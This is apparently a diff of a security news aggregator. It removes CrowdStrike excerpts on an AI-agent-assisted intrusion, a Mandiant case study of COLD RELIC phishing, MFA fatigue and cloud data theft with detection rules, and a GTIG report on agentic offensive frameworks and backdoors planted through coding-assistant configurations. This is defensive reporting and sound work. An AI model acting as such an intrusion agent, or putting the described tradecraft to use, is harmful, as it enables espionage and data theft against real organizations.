-Run a cleanup command to terminate processes, remove the added SSH key, and delete malicious Python scripts.
-
-Conduct Lightweight Directory Access Protocol (LDAP) exploration and Active Directory (AD) reconnaissance.
-
-Search for credentials on mounted NFS such as properties files, SQL dumps, and configuration files.
-
-Attempt to login on VMware vCenter via REST API.
-
-Besides adapting quickly to the target environment, the activity has been characterized by pauses ranging from eight to 21 minutes between bursts of activity, indicating manual intervention at key stages of the attack life cycle. This assessment is based on three factors -
-
-Use of exfiltrated data to inform subsequent attack steps.
-
-Strategic transitions from one attack phase to the next.
-
-Building and debugging scripts and tools following failures.
-
-"Additionally, the activity in the first case, targeting a U.S. logistics company, included the Linux command clear before major phase transitions, indicating an operator was following a live terminal during the attack," CrowdStrike said.
-
-"What's more, each successive intrusion appeared more refined than the last. The attacks became more precise and exhibited increasingly complex capabilities each time, suggesting the threat actor used a skill harness or setup designed to continuously learn from one attack to the next to streamline the agent."
-
-The use of living-off-the-land (LotL) tactics to evade detection, coupled with short dwell times and high-velocity agentic execution, represents a challenge to defenders, not only narrowing the response window, but also impede attribution efforts.
-
-It's suspected that the attacker likely has used models such as dealignai/MiMo-V2.6-Flash-RL-UNCENSORED or Zhipu AI's GLM-5.3, based on the high level of command complexity and the absence of refusal or safety leakage. The activity has not been attributed to any known threat actor or group.
-
-"While a few language artifacts suggest a Turkish-speaking operator, analysis of the activity’s time frame indicates the threat actor operated in a time zone between UTC+7 and UTC+10 (or even UTC-8 to UTC-6) and worked on Monday, Friday, and Sunday outside of standard Turkish business hours," CrowdStrike said.
-
-"This activity overall demonstrates how AI tooling is currently enabling threat actors to rapidly improve their operations in real time, in scope and quality."
-
 ### [HashiCorp CI Breach Exposes Signing Keys for Terraform and Vault](https://www.infosecurity-magazine.com/news/hashicorp-ci-breach-signing-keys/)
 2026-12-07 · Infosecurity Magazine
 
@@ -63645,9 +62411,6 @@ SEE EVO IN ACTION
 Secure AI adoption at scale with Evo
 
 Get a suite of agent-native security solutions that secure, protect, and govern AI-driven development across three loops: the code artifact, the AI workforce, and the AI applications teams build.
-
-### [India’s 2027 cybersecurity alert: Why bigger budgets may not be enough to stop AI attacks](https://news.google.com/rss/articles/CBMi2gFBVV95cUxOVG5oZGVSRTdteXpwampiMUlQRnFQbm1wU2ZZQ0tMdEIxbXZ4ZzdSMHJHc1V3Z0NscGw5NHhObThvaVgxanRPQU90eEVlTWY5RHIwNUNJX3ZwbXd5Zk96aERJZ1hYSEtFZG5uVFMwV21GeGpQU3A2c2dEaF83bXM0NFdncUEwWHk3emxmT2xCdHlsaHowU1J2Ym01ZFBMaEhad0Z5ZlF4MkdyX0drSE16N0pWOFhVbkgwUGVMVHBjVndITFlHSHEyTGpGMHJjN1pLTHhuRUhCUXVYQQ?oc=5)
-2026-12-07 · Google News: PwC · PwC
 
 ### [Age of Entitlement: Securing Entra's access packages](https://securitylabs.datadoghq.com/articles/entra-access-packages-part-3-security/)
 2026-12-07 · Datadog Security Labs · Microsoft Security
@@ -75742,6 +74505,9 @@ HBHC is an emerging cybercriminal group, with its first victim published on Nove
 
 The FIFA incident comes a few days after Spain’s top professional football league LaLiga revealed a data breach which resulted in the compromise of fans’ personal data.
 
+### [Ransomware Attacks Spike 23% in October with Recovery Taking Weeks](https://news.google.com/rss/articles/CBMihgFBVV95cUxPNnRfenpseEhzb3lQa19FOThBLXlZclpfcS1qZnp1YjJHeUV6d2tiNFpvZnJnWkFUWFpYQkRUOUkzLWVIWW1KLWpQN2pRWlpPNno2eFRreldrUm9WaVVfZFRMdFhaYjhOdW5CXzRqanBHTk1lSlBRUGw3Q1hMQkRfQ1kyTVBJZw?oc=5)
+2026-11-27 · Google News: NCC Group · NCC Group
+
 ### [Taking the bait out of phishing.](https://thecyberwire.com/podcasts/only-malware-in-the-building/29/notes)
 2026-11-27 · CyberWire Daily
 
@@ -82922,7 +81688,7 @@ A dedicated response playbook. After a compromise, check the configuration of ag
 An approved alternative instead of a flat ban. Give employees an approved AI tool, clear rules for handling data, and a fast process for approving new features. Otherwise, even a policy that looks strict on paper will only push people toward shadow AI.
 
 ### [Internet traffic and attacks during the 2026 U.S. midterm elections](https://blog.cloudflare.com/internet-traffic-2026-us-election/)
-2026-11-19 · Cloudflare Security · Cloudflare
+2026-11-19 · Cloudflare Blog · Cloudflare
 
 > We also found evidence of at least one attempt to exploit a recently disclosed critical PHP vulnerability on a state government voting website in the Western United States
 
@@ -86006,6 +84772,9 @@ Amy Ciminnisi 33:11
 
 Listeners, thanks for tuning in. I will put both of Chetan's blogs in the show notes below. We will have a brand new episode for you in another two weeks. In the meantime, you can check out Beers with Talos or subscribe to our Threat Source newsletter, which comes out every Thursday. And until then, stay safe out there.
 
+### [How NWN Is Becoming ‘The Place To Go For Cybersecurity’ In The AI Threat Landscape: Execs](https://news.google.com/rss/articles/CBMiwwFBVV95cUxNcXJiS1llR0l6cjk3N21GSlNocXk3eFZXc1dQZjNTR0ZYcWNaN21NN1U3ZHpfMzVwTzRqN2VnNjdMdnRiZWRJSTh5ZE9ZVTdZLW5xTngwalZZTnFyV2NjZHpCX29WMDJqbmtrblNuZ0VHNHkxOHVnY1A0QTJjT0swMWFhVzgtel9hcTZBaUQtaWk1WlJwNGlIMHRaeVZwSGROQVhSdVdFNDJlT3RvRE1xaTNTZm5XY253MjVOWFc1SlcxS0E?oc=5)
+2026-11-18 · Google News: Optiv · Optiv
+
 ### [Hackers Abuse Microsoft 365 Outage Confusion to Launch Fake Email Restoration Scams](https://news.google.com/rss/articles/CBMiVkFVX3lxTE42cFlXb1pqTmlyMnpwYjQtYkt0VjNtVkp4M1FvTjlQVUJFZVVPWE80UGtGNW5fU2dHNnFaTFZwVlpiejhRYkJvaGVLWXlLcG9yS2ppOXd30gFbQVVfeXFMTk5NcmdrRnlqMEhxMlJXbEw5TkxFRnh1cFBBamFLWGlsbGFnY1dfdTdRQ0NjZG9HMUZzRlQxNWw3ek1PdDNIWjNYRGJ4c25JbTJFME9NQWIybWw1NA?oc=5)
 2026-11-18 · Google News: Trellix · Trellix
 
@@ -86018,8 +84787,8 @@ Listeners, thanks for tuning in. I will put both of Chetan's blogs in the show n
 ### [Cyber attacks on local government rise 242% in half-year](https://news.google.com/rss/articles/CBMikgFBVV95cUxQOVRmZ2JScUV4RnJ0VFBDdUpPdU9qc1lnS3BTdk42Y3lxWkdIQkExZDl1dEJsWmp0UG55b1pNaHlteWhMcUtYRUctSV83RWdkYm9IVEZNbTFhaHlFOEstX1BJTUpNU1V3MGJ0bi13a2xqcW80cU9iWFdlck51NGRWcXhISm9rX1BGWFNSOU5YZURodw?oc=5)
 2026-11-18 · Google News: SonicWall · SonicWall
 
-### [How NWN Is Becoming ‘The Place To Go For Cybersecurity’ In The AI Threat Landscape: Execs](https://news.google.com/rss/articles/CBMiwwFBVV95cUxNcXJiS1llR0l6cjk3N21GSlNocXk3eFZXc1dQZjNTR0ZYcWNaN21NN1U3ZHpfMzVwTzRqN2VnNjdMdnRiZWRJSTh5ZE9ZVTdZLW5xTngwalZZTnFyV2NjZHpCX29WMDJqbmtrblNuZ0VHNHkxOHVnY1A0QTJjT0swMWFhVzgtel9hcTZBaUQtaWk1WlJwNGlIMHRaeVZwSGROQVhSdVdFNDJlT3RvRE1xaTNTZm5XY253MjVOWFc1SlcxS0E?oc=5)
-2026-11-18 · Google News: Optiv · Optiv
+### [How digital asset insurance can address theft and custody risks](https://news.google.com/rss/articles/CBMidkFVX3lxTFBodlc4bGlFQmlXc1p3TTctSFowMjlyM1BiRU5fVnlFcTU0MUFzSUtzek4zMGJYQkZSQ3JiYXE3WmpyZV9XZEZ6dUwzSmY3TE1pVDNrcTBWM010ZlNtOHBLUFRlYl9GU1M0bVJuUE5KeVZJcWJicHc?oc=5)
+2026-11-18 · Google News: EY · EY
 
 ### [KPMG Canada Clients’ Tax Data Accessed Amid Spate of Hacks](https://news.google.com/rss/articles/CBMirAFBVV95cUxQcVlMTU5aUmRTQ0NxcEVQaXdUUi01V1dNNHdxbmI2c1h0aW1yTFJHc3loSk9RbFE3Nl9JcGh2MVhOR2RTelF5djVLYUtUTmJOQTg4R19HUG9JWEFpekR4VV9sT3RFSU9LNlZnaXF4UTdkc2JBenZoejh3WVJTVXlVaV9hRWdDcWdxOVd6TkxyUmF2aS1zZTdBRVZvOFBqSjVhaVBKSFZaeVQycU12?oc=5)
 2026-11-18 · Google News: KPMG · KPMG
@@ -86029,9 +84798,6 @@ Listeners, thanks for tuning in. I will put both of Chetan's blogs in the show n
 
 ### [KPMG Canada says client documents accessed in cybersecurity breach - National](https://news.google.com/rss/articles/CBMiZkFVX3lxTFBOWHhqQVdLOFVWMlg1eEJwOE5PVFd0SDFnQUQtX1drdm9scG9wZF9lQVRBcUdjRmNfbVlfT19CYUY3cVMwcXlmZlgtTzBuOGJHb09oOTViTkt6NllxWXFkaENCUFktUQ?oc=5)
 2026-11-18 · Google News: KPMG · KPMG
-
-### [How digital asset insurance can address theft and custody risks](https://news.google.com/rss/articles/CBMidkFVX3lxTFBodlc4bGlFQmlXc1p3TTctSFowMjlyM1BiRU5fVnlFcTU0MUFzSUtzek4zMGJYQkZSQ3JiYXE3WmpyZV9XZEZ6dUwzSmY3TE1pVDNrcTBWM010ZlNtOHBLUFRlYl9GU1M0bVJuUE5KeVZJcWJicHc?oc=5)
-2026-11-18 · Google News: EY · EY
 
 ### [What Business Email Compromise (BEC) Looks Like & How to Catch It](https://www.huntress.com/blog/what-bec-looks-like)
 2026-11-18 · Huntress Blog · Huntress
@@ -87384,195 +86150,6 @@ Managed ITDR stops identity attacks in Microsoft 365 as they unfold, to deliver 
 Get full‑fidelity Microsoft security, operationalized for lean teams
 
 If your Microsoft tenant and Defender for Endpoint is already connected to Huntress, Huntress is now automatically leveraging the extended set of your Defender ecosystem data. If you're new to Huntress, book a demo and we'll walk you through how we help you maximize the value you receive from your Microsoft licensing.
-
-### [COLD RELIC: A Case Study in Impersonation and Compromise](https://cloud.google.com/blog/topics/threat-intelligence/cold-relic-a-case-study-in-impersonation-and-compromise/)
-2026-11-17 · Google Threat Intel (Mandiant) · Mandiant
-
-> While Google Threat Intelligence Group (GTIG) has tracked and disrupted COLD RELIC phishing campaigns since 2015, recent Mandiant incident response investigations have uncovered...
-
-Written by: Josh Murchie, John Wolfram, Joseph Spero, Peter Ukhanov, Fernando Tomlinson, Jr., Wesley Shields
-
-Introduction
-
-Over the past year, Mandiant has responded to a series of linked intrusions demonstrating how Russian cyber espionage group COLD RELIC (formerly tracked as COLDRIVER and UNC4057; also known as Star Blizzard, Callisto, and Gossamer Bear) turns a single cloud compromise into a springboard for ongoing third party compromise and espionage. Most recently, Mandiant investigated a 2026 compromise at a US-based organization where COLD RELIC directly weaponized data, the corporate staff directory, and identities stolen during a late-2025 compromise, which Mandiant also investigated, at a separate US-based organization.
-
-COLD RELIC is a Russian state-sponsored threat group that the US Department of Justice (DOJ) has assessed operates within Russia's Federal Security Service (FSB). The group is known for implementing sophisticated phishing and malware campaigns with the aim to gain access to information of strategic or political relevance to the Russian government, as well as to leverage compromised access to target compromised individuals’ broader social and professional networks. Once COLD RELIC compromises a target, it uses stolen emails and data to establish authentic pretexts and impersonate contacts when reaching out to subsequent targets. While COLD RELIC has largely maintained a low profile, yielding minimal public reporting relative to other Russia-nexus threat actors, it has been highly successful at compromising high-value targets (including government officials, defense contractors, and non-governmental organizations (NGOs) across Europe and North America) while maintaining a consistent operational tempo.
-
-While Google Threat Intelligence Group (GTIG) has tracked and disrupted COLD RELIC phishing campaigns since 2015, recent Mandiant incident response investigations have uncovered critical new insights into the group’s social engineering and post-compromise tradecraft. We are sharing this end-to-end analysis—along with actionable detection and hardening guidance—to help organizations defend against COLD RELIC’s ongoing use of stolen pretexts, localized residential proxies, and cross-cloud identity abuse. As part of our efforts to thwart this threat actor, we issue Government-backed attack alerts when we detect COLD RELIC targeting Google accounts. COLD RELIC remains an active threat; GTIG has observed evidence of new phishing operations as recently as November 2026.
-
-Threat Detail
-
-Over more than a decade of tracking COLD RELIC alongside Mandiant incident response investigations, we have observed the group continually refine how it leverages data harvested from one intrusion to enable follow-on operations against downstream targets. In late 2025, COLD RELIC downloaded a large volume of data from a US-based organization, searching for names, email addresses, and email archives, likely to fulfill broader intelligence requirements. In 2026, Mandiant investigated a subsequent COLD RELIC intrusion at a second US-based organization where phishing URL parameters and impersonation pretexts indicated that COLD RELIC likely leveraged contact and relationship context from the first organization to target the second.
-
-One of the hallmarks of COLD RELIC phishing campaigns is the use of a compromised website as the initial link that will redirect the target to the actual phishing domain. This provides COLD RELIC with a layer of misdirection and hides their phishing domains, while also giving them a chance to fingerprint anyone visiting the link to determine if they should be redirected or not. A COLD RELIC phishing link usually contains a parameter on the end of it with a value that is set by the attacker and often indicates a relationship to a previous victim or what the lure is. For example, a URL might look like these (though this is not always the case):
-
-https://compromised.example.com/some_path/some_file.php?file=<previous_victim_name> https://compromised.example.com/some_path/some_file.php?ref=<lure_name>
-
-Figure 1: Sample URLs incorporating targeted individuals’ names or lure topics
-
-During Mandiant’s incident response investigation at the second US-based organization, responders identified that COLD RELIC initiated contact over an encrypted messaging app while impersonating an employee from the first victim organization. In parallel, GTIG correlated a COLD RELIC redirector URL from the intrusion that had been submitted to VirusTotal in June 2026, whose query parameter referenced the first victim organization.
-
-Case Study 1 - Stolen Credentials to Data Exfiltration
-
-During the late-2025 intrusion, GTIG observed COLD RELIC operators compromise the cloud productivity environment of a US-based organization. To gain initial access, COLD RELIC leveraged a residential proxy network in the US located in close geographical proximity to the victim. COLD RELIC authenticated using the stolen credentials of a Super Admin account, in combination with a multi-factor authentication (MFA) push notification fatigue attack. After the victim user accepted an MFA request, COLD RELIC registered a device model previously unseen within the tenant of the victim organization. COLD RELIC leveraged passkeys, MFA backup codes, and rogue MFA devices to retain access throughout the intrusion.
-
-COLD RELIC used the privileges of the compromised Super Admin account to download the contents of the entire organization’s cloud storage drive by both mass sharing files to a COLD RELIC-operated email account and downloading files directly. While operating inside the tenant of the victim organization, COLD RELIC accessed the Admin Console, queried Admin security investigation and email audit logs to check defensive visibility, and viewed, modified, and deleted Alert Center notifications to remove forensic evidence of the initial intrusion. COLD RELIC also exported full employee lists and initiated a domain-wide data export via Google Workspace Customer Takeout using Super Admin privileges. Unlike individual end-user Google Takeout, Customer Takeout is an administrative tenant-wide export tool; these requests are logged in Google Workspace Admin audit logs (CUSTOMER_TAKEOUT_CREATED), and administrators can also disable Google Takeout for users at the organizational level.
-
-Following mass data theft and antiforensics activities, COLD RELIC maintained access to the victim organization for several months and performed additional activities including:
-
-Email inbox sync via OAuth to external email clients
-
-Reauthentication using unrevoked attacker-enrolled passkeys that persisted across password and session resets and bypassed device registration controls
-
-Targeted cloud drive document access related to credentials, email archives, personnel information, and other documents relevant to COLD RELIC’s intelligence collection requirements
-
-When the threat actor was removed from the victim organization’s infrastructure, GTIG observed COLD RELIC leveraging email accounts impersonating employees of the victim organization. These impersonated accounts were used to target both internal employees and associates within the same professional circles with renewed social engineering attempts.
-
-Case Study 2 - Leveraging Previous Compromise - Initial Approach
-
-During the second intrusion, COLD RELIC demonstrated competency in navigating multi-cloud environments and federated authentication mechanisms. GTIG observed COLD RELIC operators compromise a Microsoft Entra ID user account of a US-based organization that used Entra ID as its federated single sign-on (SSO) identity provider for Google Workspace. To gain initial access, COLD RELIC impersonated an employee of the organization impacted in Case Study 1 to establish a pretext for communications over a secure messaging app. The threat actor ultimately shared phishing links during the course of the conversation. These phishing links, designed to steal credentials and authentication tokens for Entra ID, redirected the victim to document lures relevant to the ongoing conversation in order to avoid raising suspicion. Upon successful authentication using the stolen credentials, COLD RELIC registered and used a new MFA device in the SSO solution to retain access to the user account throughout the intrusion.
-
-A redacted and abbreviated version of the social engineering conversation is included below (image generated with LLMs):
-
-Figure 2: Redacted, LLM-generated depiction of observed threat actor social engineering engagement
-
-By impersonating someone known in the same professional circles as the new target, COLD RELIC increased their chance of phishing success. Ultimately, in this case, COLD RELIC was able to obtain credentials to the organization and perform bulk download of files accessible in the compromised user’s cloud drive.
-
-Post-Compromise Activity
-
-After gaining initial access to an organization, COLD RELIC registers rogue MFA devices, passkeys, and MFA backup codes to establish long-term persistence. Once persistence is secured, COLD RELIC conducts aggressive data collection and exfiltration operations, accessing email, chat, and cloud storage repositories. While COLD RELIC's primary objective post-compromise is mass collection and download of files and email archives, it simultaneously performs targeted queries for specific terms of interest. In particular, COLD RELIC searches for credentials, personnel information, email archives (.pst files), and documents related to their collection requirements. Additionally, COLD RELIC seeks out data that can support subsequent spear-phishing operations, including organizational rosters, contact lists, resumes, and event schedules to build convincing pretexts for future targets.
-
-Beyond seeking out data to support subsequent operations, COLD RELIC also appeared to repurpose the account used in Case Study 2 for follow on targeting. After the compromise, the encrypted messaging application used for the initial approach recorded that the threat actor changed their profile name to a completely new person. GTIG believes this new persona was likely used to continue to target other organizations in the same professional circles in a similar manner to both of the cases documented here.
-
-Outlook and Implications
-
-COLD RELIC’s campaigns demonstrate the convergence of human-centric social engineering and cloud identity abuse. By obtaining access to strategic personnel rosters and operational documents, Russian intelligence services turn legitimate business communications into attack vectors against trusted partners. Their ability to navigate across multiple cloud ecosystems highlights that organizations must defend their entire identity estate holistically. GTIG will continue to track, disrupt, and expose COLD RELIC infrastructure to protect global cloud users.
-
-Remediation and Hardening
-
-As previously mentioned, GTIG has observed COLD RELIC heavily rely on residential proxy networks in the course of their intrusions. Moreover, the group goes one step further in obfuscating their activities by selecting proxies that geolocate to the same approximate location as their victim users, thereby avoiding impossible travel or other heuristic-based alerting mechanisms. GTIG recommends enriching authentication logs with residential proxy and VPN IP reputation feeds, alerting on sudden residential ASN shifts for privileged accounts, and applying conditional access policies to block or detect logons from known proxy networks.
-
-In some cases, the severity and scope of COLD RELIC intrusions were amplified due to users storing credentials and other secrets within their organization’s cloud storage platforms. This enabled COLD RELIC to pivot to additional accounts or services that it would not have otherwise been able to access, including users’ personal accounts which are typically unmonitored by their employers. Organizations can implement cloud storage Data Loss Prevention (DLP) policies, such as Google Workspace’s Security & Data Protection, to warn or block users attempting to create, upload, or externally share files matching sensitive patterns.
-
-In at least one case, GTIG observed that a victim organization identified the intrusion and attempted to remediate COLD RELIC’s access to their cloud tenant via password resets for impacted accounts. However, because the threat actor hijacked sessions and the victim organization failed to also revoke all existing sessions for the accounts in question, COLD RELIC maintained access. In similar circumstances, such as Business Email Compromise (BEC) intrusions, GTIG recommends organizations revoke all user sessions in addition to forcing password resets for impacted accounts.Organizations should implement the following recommendations:
-
-Identity & Multi-Factor Authentication
-
-Enforce Phishing-Resistant MFA (FIDO2 / WebAuthn): Replace SMS, voice, and push notifications with hardware security keys (e.g., Titan Security Keys). Hardware keys are bound to the origin URL and cannot be intercepted by AiTM reverse proxies or approved via fatigue attacks.
-
-Restrict and Audit Passkey Registrations: Monitor identity logs for passkey registrations and rogue device enrollments, particularly on administrative accounts.
-
-Harden MFA Registration: Require existing administrators or out-of-band identity verification to approve new MFA devices or secondary authenticators (such as Microsoft Authenticator or passkeys).
-
-Organizations and individuals may consider enrolling in the Advanced Protection Program.
-
-Session Management & Incident Response
-
-Mandate Session & OAuth Revocation in BEC Playbooks: When remediating suspected account compromise, password changes alone are insufficient. Administrators must immediately revoke all active browser sessions, refresh tokens, and authorized third-party OAuth app permissions across both Google Workspace and Microsoft Entra ID, and remove any unauthorized passkeys, backup codes, or MFA devices.
-
-Audit Third-Party OAuth Grants: Continuously review authorized third-party applications in Google Workspace and Microsoft 365, flagging unexpected native desktop email clients (e.g., Thunderbird) or external mail services (e.g., Proton Mail).
-
-Network & Infrastructure Controls
-
-Detect & Block Residential Proxy Logons: Restrict administrative access from consumer ISPs, VPNs, and known residential proxy ASN ranges (e.g., AS5650, AS20115).
-
-Cross-Cloud DLP Policies: Deploy Data Loss Prevention (DLP) rules across cloud storage (Google Drive, OneDrive, SharePoint) to alert on documents containing sensitive terms (e.g., passwords, roster, .pst) or to restrict mass external file-sharing.
-
-Detections
-
-Observed Activity
-
-MITRE ATT&CK Mapping
-
-Detection Opportunity
-
-MFA Fatigue Attack
-
-T1621: Multi-Factor Authentication Request Generation
-
-Monitor for MFA Spam: Alert on multiple failed login or MFA challenge events for a single user in a short timeframe, followed closely by a successful authentication from the same IP address.
-
-OAuth Abuse & Mail Sync
-
-T1114.002: Email Collection: Remote Email Collection
-
-T1528: Steal Application Access Token
-
-Unapproved OAuth Scopes: Alert on new OAuth authorizations (Authorize event in GWS OAuth logs) granting broad scopes (e.g., https://mail.google.com/) to non-standard or unapproved email clients like Proton or Thunderbird.
-
-Automated Data Exfiltration Attempt
-
-T1119: Automated Collection
-
-Customer Takeout Initiation: Generate alerts for the creation of any tenant-wide collection or export (e.g., Customer Takeout Created in GWS Admin logs), as this is a technique that can result in data exfiltration of an entire tenant.
-
-Data Theft via Bulk Download
-
-T1530: Data from Cloud Storage
-
-Anomalous Download Volume: Monitor logs for spikes in file downloads (e.g. Download events in GWS Drive logs) by a single user within a short period of time, particularly originating from non-corporate ASNs/IPs or known residential proxy networks.
-
-Data Theft via External Sharing
-
-T1567.002: Exfiltration to Cloud Storage
-
-External File Sharing Anomalies: Monitor logs for a spike in documents being shared externally (e.g., GWS Drive User Sharing Permissions Change or Visibility changed to shared_externally), particularly to free email providers (e.g., @gmail.com).
-
-Device & Passkey Enrollment
-
-T1098.005: Account Manipulation: Device Registration
-
-New MFA/Device Enrollment: Alert on new passkey enrollments (e.g., GWS Passkey enrolled events) or device registrations (GWS Device Registered events), particularly when originating from unexpected geographic locations or immediately following an MFA fatigue pattern.
-
-Use of MFA Backup Codes
-
-T1078.004: Valid Accounts: Cloud Accounts
-
-Backup Code Usage: Monitor logs for authentications with MFA backup codes (e.g., GWS User logs where the Login Challenge Type is Backup code), particularly if it originates from a non-corporate ASN or known residential proxy networks.
-
-Impairing Defenses via Alert Deletion
-
-T1562.008: Impair Defenses: Disable or Modify Cloud Logs / Alerts
-
-Alert Center Tampering: Alert on any user modifying or deleting security alerts (e.g., Batch Delete Operation Performed events in GWS Admin logs), particularly if the user is deleting alerts related to their own account or critical severity alerts (e.g., GWS Government-backed attack alerts).
-
-Internal Reconnaissance via User List
-
-T1087.004: Account Discovery: Cloud Account
-
-Directory Export: Alert on domain user exports (e.g., User List Download events in GWS Admin logs). While admins may do this legitimately, it should be heavily scrutinized, particularly when performed from unknown devices.
-
-Forensic Counter-Investigation
-
-T1082: System Information Discovery
-
-Admin Log Querying: Monitor logs for users performing audit log queries (e.g., Investigation Query events in GWS Admin logs). Unexpected querying of security, access, or audit logs may indicate a threat actor attempting to perform counter-forensics.
-
-Searching for Passwords & Archives
-
-T1083: File and Directory Discovery
-
-T1552.001: Credentials In Files
-
-Sensitive File Search: Monitor logs for file directory keyword searches (e.g., Item search performed events in GWS Drive logs) containing terms related to archives or credentials such as .pst, .bak, password, cred, or repeated accesses/downloads of documents explicitly titled with credential-related keywords.
-
-Google Security Operations (SecOps)
-
-Google SecOps customers have access to these broad category rules and more under the Mandiant Frontline Threats rule pack. The activity discussed in the blog post is detected in Google SecOps under the rule names:
-
-Google Workspace Successful MFA Fatigue Attack
-
-Google Workspace Customer Takeout Initiated
-
-Google Workspace Alert Center Alert Deletion
-
-Google Workspace Directory User List Download
-
-Google Workspace Drive Bulk External or Freemail File Sharing
-
-Google Workspace Device or Passkey Enrollment Following MFA Fatigue
-
-Google Workspace OAuth Broad Mail Scope Granted to Unapproved Client
 
 ### [Uncovering GhostMap: The Rootkit Behind Shai-Hulud’s Rusty Cousin](https://www.aquasec.com/blog/ironworm-ebpf-rootkit-ghostmap-linux/)
 2026-11-17 · Aqua Security Blog · Aqua Security
@@ -90598,253 +89175,6 @@ Researchers analyzed Russia-linked Turla’s Cereal toolset, a cyberespionage pl
 
 The post 16th November – Threat Intelligence Report appeared first on Check Point Research.
 
-### [GTIG AI Threat Tracker: Agentic Threat Activity Crosses a Significant Threshold](https://cloud.google.com/blog/topics/threat-intelligence/agentic-threat-activity-crosses-a-significant-threshold/)
-2026-11-16 · Google Threat Intel (Mandiant) · Mandiant
-
-> We found that LLMs are transforming not only the speed of vulnerability discovery and exploitation, but also the types and risk profiles of the flaws being uncovered
-
-Written by: Aurora Blum, Kelli Vanderlee, Jess Xia, David Mainor
-
-Executive Summary
-
-As threat actors increasingly move beyond basic prompting to deploying autonomous multi-agent frameworks, automated vulnerability exploitation pipelines, and alternative monetization schemes like LLMJacking, the adversarial AI landscape has reached a critical inflection point. In this update, Google Threat Intelligence Group (GTIG) and Mandiant examine how adversaries across the cyber crime, espionage, and information operations spectrum are operationalizing generative AI to compress attack timelines, scale operations, and execute multi-stage intrusions at machine speed.
-
-Key trends over the last quarter include:
-
-Shift to Autonomous Workflows and Multi-Agent Frameworks: Adversary tradecraft has continued to transition beyond manual prompting to deploying autonomous multi-agent offensive frameworks—such as ARTEX, CAIRN, CyberStrikeAI, and PentAGI—to execute multi-stage intrusions at greater operational velocity.
-
-Automated Vulnerability Research and Exploitation: Threat actors are increasingly leveraging LLMs and agentic frameworks to fully automate the reverse engineering of patches via differential analysis, allowing them to rapidly weaponize n-day vulnerabilities and scale exploitation pipelines against internet-facing servers without human intervention.
-
-Monetization and Infrastructure Abuse: Financially motivated threat actors continue to profit from LLMJacking by stealing LLM credentials and cloud resources from compromised enterprise environments and reselling access to high-performance AI models through underground proxy services (e.g., LLM Mixers).
-
-LLM Integration in Information Operations (IO): State-sponsored groups, commercial Influence-as-a-Service (IaaS) vendors, and inauthentic political monetization networks now routinely use LLMs in their operations to produce synthetic media at scale, create localized personas, and automate cross-platform distribution.
-
-Targeted Espionage and Supply Chain Evolution: Cyber espionage groups are leveraging LLMs for target research, automated data analysis, and novel supply chain attack vectors—such as manipulating autonomous coding assistant configurations to drop backdoors during local execution.
-
-Grounded in telemetry from frontline Mandiant incident response engagements, global threat actor tracking, and live platform defenses, this report details how state-sponsored espionage groups, financially motivated cyber criminals, and IO threat actors are operationalizing LLMs in the wild.
-
-At Google, we are committed to developing AI boldly and responsibly. Our multifaceted defense strategy integrates proactive model-level safeguards, specialized threat intelligence, and targeted containment protocols to protect our customers and infrastructure. We continuously harden our models against misuse, mitigate malicious activity through proactive disruption of bad actor projects and accounts, and use our autonomous Google AI Threat Defense architecture and BeyondZero to operationalize security, continuous monitoring, and responding at machine speed across enterprise environments.
-
-Multi-Agent Frameworks in Cyber Intrusions
-
-While previous milestones documented in our quarterly research highlighted nascent adversary interest in agentic capabilities, GTIG and Mandiant have now observed multiple threat actors abusing open source, agentic penetration-testing (pentesting) frameworks to automate discrete phases and specific operational tasks during live intrusions.
-
-Threat actor adoption of these frameworks represents a paradigm shift towards intrusions occurring at machine speed, with the automated chaining of complex attack paths scaling operations significantly. While the mechanics of the intrusions remain the same, such as using compromised credentials and targeting unpatched systems, the speed and scale at which frameworks can exploit these known weaknesses introduces a new defensive challenge.
-
-Figure 1: Multi-agent LLM offensive frameworks
-
-In addition to the now highly-publicized pentesting tool ARTEX, threat actors are actively leveraging additional open source, multi-agent frameworks such as CAIRN, CyberStrikeAI, and PentAGI. We have also observed evidence of threat actor experimentation with custom-built harnesses. These frameworks share several core capabilities: discovering and exploiting low-complexity vulnerabilities, using LLMs to generate single-use payloads on-demand, and using real-time execution feedback to dynamically adjust tactics.
-
-GTIG has independently observed open source tools CAIRN and PentAGI deployed in the wild, and has seen experimentation with CyberStrikeAI and HexStrike AI.
-
-CAIRN: an open source, multi-agent pentesting framework that implements an OODA (Observe, Orient, Decide, Act) loop where specialized agents collaborate via a shared "blackboard" to autonomously navigate from an initial parameter (e.g., a target IP address) toward an operational objective. GTIG observed CAIRN used in intrusion activity against targets including in the aerospace sector in the US.
-
-CyberStrikeAI: an open source, LLM-native offensive framework which functions as a "single pane of glass" for cyber operations. The core architecture consists of a Go-based backend API acting as a C2 and orchestration server and connects commercial and open-weight LLMs to over 100 security tools, YAML attack recipes, and custom scripts to automate end-to-end attack chains.
-
-HexStrike AI: an open source offensive Model Context Protocol (MCP)-integrated harness that enables LLM clients to directly connect to over 150 pre-installed offensive security tools. Operating through a dual-component architecture, the framework wraps standard utilities across reconnaissance, web application testing, exploitation, and binary analysis into callable functions coordinated by more than 12 specialized autonomous sub-agents.
-
-PentAGI: an open source autonomous offensive framework designed to lower technical barriers for entry-level operators running complex campaigns. Between late August and early October 2026, GTIG tracked a threat actor using a customized attack orchestration platform built off of the open source version of PentAGI used to conduct systematic reconnaissance and vulnerability scanning against a wide range of organizations in Asia.
-
-We have observed several threat actors separately experimenting with the use of these frameworks and harnesses, including financially motivated, as well as suspected espionage threat actors with a PRC nexus. This includes evidence that a PRC-nexus group was developing its own automated attack framework for likely use in cyber espionage operations. These observations additionally extend to the use of other tools and services, such as ZeroHollow, an inference service used for exploit development and LLM routing, and Agent Zero, an open source agent framework which features autonomous code execution and dynamic tool generation.
-
-Given the low barrier to entry, ease of integrating new exploits, and massive scaling potential, we believe it is highly likely that threat actors will continue to use these frameworks in campaigns targeting organizations globally. Concurrently, as capabilities evolve, we suspect these operations will continue to move further along the autonomous scale, approaching fully agentic intrusions. Notably, while these frameworks are capable of significantly compressing attack timelines to machine speed and achieving operational objectives, they currently trade stealth for velocity. Unrestricted autonomous execution generates forensic traffic, relies on recognizable identifiers, and leaves behind distinct code-level traces; while these artifacts increase the likelihood of detection and mitigation, these tools remain highly capable of achieving operational objectives. As the sophistication of these tools and underlying LLMs increases, we anticipate not only reduced human involvement in these operations but also increased stealth and sophistication of the activity.
-
-Figure 2: LLM maturity timeline
-
-Mitigations
-
